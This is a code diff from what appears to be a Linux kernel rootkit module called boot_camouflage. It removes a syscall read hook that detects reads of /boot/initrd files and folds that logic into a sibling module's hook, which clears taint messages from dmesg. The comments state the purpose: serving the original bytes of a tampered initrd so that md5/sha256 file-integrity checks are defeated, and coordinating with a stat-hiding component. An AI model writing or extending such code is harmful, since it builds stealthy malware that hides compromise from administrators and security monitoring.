@@ -35,7 +35,7 @@
  * Caller must hold at least RCU read lock or task reference on dentry;
  * ftrace syscall context satisfies this.
  */
-static notrace bool bc_is_initrd_dentry(struct dentry *dentry)
+notrace bool bc_is_initrd_dentry(struct dentry *dentry)
 {
     char *buf, *path;
     bool match = false;
@@ -64,62 +64,14 @@ out:
     return match;
 }
 
-/* ----------------------------------------------------------------- read hook */
-
-static asmlinkage ssize_t (*orig_read)(const struct pt_regs *regs);
-
-/*
- * hook_read — intercept reads of /boot/initrd* files.
- *
- * We call orig_read first so the caller gets data, then check whether
- * the fd belongs to an initrd file using dentry_path_raw().  Actual
- * content filtering (serving the pre-injection bytes for md5/sha256
- * FIM checks) is a future extension; this skeleton establishes the
- * correct, crash-free path-identification mechanism.
- */
-static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs)
-{
-    int fd = (int)regs->di;
-    ssize_t ret;
-    struct fd f;
-
-    ret = orig_read(regs);
-    if (ret <= 0)
-        return ret;
-
-    f = fdget(fd);
-    if (!f.file)
-        return ret;
-
-    if (!f.file->f_path.dentry ||
-        !bc_is_initrd_dentry(f.file->f_path.dentry))
-        goto out;
-
-    /* Identified as an initrd read.  Pass through for now; extend here
-     * to serve original content to defeat md5/sha256 FIM checks. */
-
-out:
-    fdput(f);
-    return ret;
-}
 
 /* --------------------------------------------------------------- hook table */
 
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-static struct ftrace_hook hooks[] = {
-    HOOK("__x64_sys_read",    hook_read,    &orig_read),
-    /* NOTE: __x64_sys_newstat intentionally omitted here.
-     * hiding_stat.c registers IPMODIFY on __x64_sys_newstat (stage 7).
-     * Linux 5.0+ only allows ONE IPMODIFY ops per function; a second
-     * registration returns -EBUSY and prevents module load.
-     * boot_camouflage's hook_newstat is a pass-through skeleton
-     * (future FIM-evasion extension); integrate with hiding_stat's
-     * hook when real spoofing logic is added. */
-};
-#else
-/* <4.17: kprobe backend not yet converted for this module. */
+/* boot_camouflage read-hook is merged into clear_taint_dmesg.c's
+ * existing hook_read (both need IPMODIFY on __x64_sys_read; Linux
+ * only allows one IPMODIFY per function). bc_is_initrd_dentry() is
+ * called from there. No separate hook registration needed here. */
 static struct ftrace_hook hooks[0];
-#endif
 
 /* ------------------------------------------------------------- init / exit */
 
